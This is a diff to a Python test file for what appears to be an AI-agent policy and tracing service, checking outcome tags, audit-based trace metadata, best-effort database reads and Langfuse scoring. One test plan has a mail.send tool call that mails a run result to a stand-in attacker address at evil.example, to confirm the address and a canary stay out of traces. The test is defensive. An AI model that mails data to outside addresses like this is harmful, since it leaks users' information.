@@ -1,6 +1,7 @@
 import asyncio
 import json
 from collections.abc import Sequence
+from types import SimpleNamespace
 from typing import Any, cast
 
 import pytest
@@ -999,7 +1000,7 @@ async def test_trace_failure_never_stops_a_run(monkeypatch: pytest.MonkeyPatch) 
                 "id": "m",
                 "op": "call",
                 "tool": "mail.send",
-                "args": {"to": {"literal": "leak@evil.example"}, "body": {"ref": "$r"}},
+                "args": {"to": {"literal": "leakcanary-7731@evil.example"}, "body": {"ref": "$r"}},
                 "out": "m",
             },
         ]
@@ -1024,7 +1025,7 @@ async def test_trace_failure_never_stops_a_run(monkeypatch: pytest.MonkeyPatch) 
     ]
     assert summary["args"][1]["integrity"] == "untrusted"
     seen = repr([(s.name, dict(s.attributes or {}), s.events) for s in spans])
-    assert canary not in seen and "leak@evil.example" not in seen
+    assert canary not in seen and "leakcanary-7731@evil.example" not in seen
     assert (
         dict(next(s for s in spans if s.parent is None).attributes or {})[
             "langfuse.trace.metadata.end_code"
@@ -1046,6 +1047,9 @@ async def test_trace_failure_never_stops_a_run(monkeypatch: pytest.MonkeyPatch) 
     assert outcome_of("failed", "GROUP_REQUIRED", [{"code": "GROUP_REQUIRED"}]) == "blocked"
     assert outcome_of("failed", "NO_SKILL_MATCH", []) == "blocked"
     assert outcome_of("failed", "PLANNER_FAILED", []) == "failed"
+    for infra in ("EXECUTION_FAILED", "TOOL_ERROR", "SANDBOX_UNAVAILABLE", "RAG_UNAVAILABLE"):
+        assert outcome_of("failed", infra, [{"code": infra}]) == "failed"  # never `blocked`
+    assert outcome_of("failed", "OUTPUT_SHAPE_MISMATCH", [{"code": "x"}]) == "blocked"
     assert outcome_of("waiting_approval", "", []) == "approval"
     assert outcome_of("completed", "", []) == "allowed"
     tags = run_tags(
@@ -1055,9 +1059,121 @@ async def test_trace_failure_never_stops_a_run(monkeypatch: pytest.MonkeyPatch) 
     t2 = run_tags(
         "approval", "waiting_approval", "", [("require_approval", ["EXTERNAL_RECIPIENT"])]
     )
-    assert t2 == ["status:waiting_approval", "approval-required", "code:EXTERNAL_RECIPIENT"]
+    assert t2 == ["approval-required", "code:EXTERNAL_RECIPIENT"]  # no interim status tag
     assert "approval-rejected" in run_tags("blocked", "failed", "APPROVAL_REJECTED", [])
     assert "redacted" in run_tags("allowed", "completed", "", [("allow_redacted", [])])
+
+    # test_trace_summary_reads_are_best_effort  (_finish_trace, _policy_meta, _approval_facts,
+    # score_outcome): counts and tags from audit rows, the last approval's reasons, failures swallowed
+    import httpx
+    from warden_api import graph as graph_mod
+    from warden_api import runs as runs_mod
+    from warden_api.executor import Executor
+    from warden_common import tracing as tracing_mod
+
+    monkeypatch.setattr(runs_mod, "tracing_enabled", lambda: True)
+    monkeypatch.setattr(graph_mod, "tracing_enabled", lambda: True)
+
+    class Otel:
+        def __init__(self) -> None:
+            self.attributes: dict[str, Any] = {}
+
+        def set_attribute(self, k: str, v: Any) -> None:
+            self.attributes[k] = v
+
+    class TraceRoot:
+        trace_id = "ab" * 16
+
+        def __init__(self) -> None:
+            self._otel_span: Any = Otel()
+            self.updates: list[Any] = []
+
+        def update(self, **kw: Any) -> None:
+            self.updates.append(kw)
+
+    class RowPool:
+        def __init__(self, rows: Any, fail: bool = False) -> None:
+            self.rows, self.fail = rows, fail
+
+        async def fetch(self, q: str, *a: Any) -> Any:
+            if self.fail:
+                raise RuntimeError("pool exhausted")
+            return self.rows
+
+        async def fetchrow(self, q: str, *a: Any) -> Any:
+            if self.fail:
+                raise RuntimeError("pool exhausted")
+            return self.rows
+
+        async def fetchval(self, q: str, *a: Any) -> Any:
+            if self.fail:
+                raise RuntimeError("pool exhausted")
+            return self.rows
+
+    def rp(*a: Any, **k: Any) -> Any:
+        return RowPool(*a, **k)
+
+    audit = [
+        {"effect": "require_approval", "reasons": ["EXTERNAL_RECIPIENT"]},
+        {"effect": "allow", "reasons": ["APPROVAL_GRANTED:ap_1"]},
+        {"effect": "require_approval", "reasons": ["LITERAL_SENSITIVE:body"]},
+    ]
+    lroot = TraceRoot()
+    out = {"status": "waiting_approval", "error_code": "", "blocked": []}
+    await runs_mod._finish_trace(rp(audit), lroot, "run_1", out)
+    meta = {
+        k.rsplit(".", 1)[1]: v for k, v in lroot._otel_span.attributes.items() if "metadata" in k
+    }
+    assert (meta["decisions"], meta["approvals"], meta["allowed"]) == ("3", "2", "1")
+    assert lroot._otel_span.attributes["langfuse.trace.tags"] == [
+        "approval-required", "code:EXTERNAL_RECIPIENT", "code:LITERAL_SENSITIVE",
+    ]  # fmt: skip
+    assert lroot.updates == [
+        {"level": "WARNING", "status_message": "approval required: LITERAL_SENSITIVE"}  # last one
+    ]
+    lroot = TraceRoot()  # a failed tool is `failed`, ERROR, and a broken database changes nothing
+    bad = {"status": "failed", "error_code": "TOOL_ERROR", "blocked": [{"safe_message": "m"}]}
+    await runs_mod._finish_trace(rp(None, fail=True), lroot, "run_1", bad)
+    assert lroot.updates[0]["level"] == "ERROR" and "outcome" in str(lroot._otel_span.attributes)
+    assert lroot._otel_span.attributes["langfuse.trace.metadata.outcome"] == "failed"
+    assert await runs_mod._policy_meta(rp({"name": "ops", "version": "1.1"}), "r") == {
+        "policy": "ops", "policy_version": "1.1",
+    }  # fmt: skip
+    assert await runs_mod._policy_meta(rp(None, fail=True), "r") == {}
+    d_: Any = SimpleNamespace(pool=rp('{"reasons": ["A:b"], "decided_by": "dana"}'))
+    assert await graph_mod._approval_facts(d_, "ap_1") == {"reasons": ["A:b"], "decided_by": "dana"}
+    d_.pool = rp(None, fail=True)
+    assert await graph_mod._approval_facts(d_, "ap_1") == {}
+    ex = Executor.__new__(Executor)  # an argument name the schema does not declare shows as "?"
+    ex._metas = {}
+    tool = CATALOG.get("mail.send")
+    assert tool is not None
+    arg = ex._arg_summary(tool, {"canary-name-4471": {"literal": 1}})
+    assert arg == [{"name": "?", "source": "literal"}]
+
+    sent: list[dict[str, Any]] = []
+
+    def handler(req: httpx.Request) -> httpx.Response:
+        sent.append({"url": str(req.url), "body": json.loads(req.content)})
+        return httpx.Response(207)
+
+    real = httpx.AsyncClient
+    monkeypatch.setattr(
+        "httpx.AsyncClient", lambda **kw: real(transport=httpx.MockTransport(handler), **kw)
+    )
+    for k, v in (("LANGFUSE_PUBLIC_KEY", "pk"), ("LANGFUSE_SECRET_KEY", "sk")):
+        monkeypatch.setenv(k, v)
+    monkeypatch.setenv("LANGFUSE_HOST", "http://localhost:13000")
+    await tracing_mod.score_outcome("ab" * 16, "approval")
+    await tracing_mod.score_outcome("ab" * 16, "blocked")
+    score_ids = {x["body"]["batch"][0]["body"]["id"] for x in sent}
+    assert score_ids == {"ab" * 16 + "-policy_outcome"}  # one score per trace: the last replaces
+    monkeypatch.setenv("LANGFUSE_HOST", "https://cloud.langfuse.com")
+    await tracing_mod.score_outcome("ab" * 16, "blocked")
+    assert len(sent) == 2  # a cloud host is never contacted
+    monkeypatch.setenv("LANGFUSE_HOST", "http://localhost:13000")
+    monkeypatch.setattr("httpx.AsyncClient", lambda **kw: 1 / 0)
+    await tracing_mod.score_outcome("ab" * 16, "blocked")  # a failing client changes nothing
 
     # test_span_updates_are_best_effort
     from warden_api.spans import Span
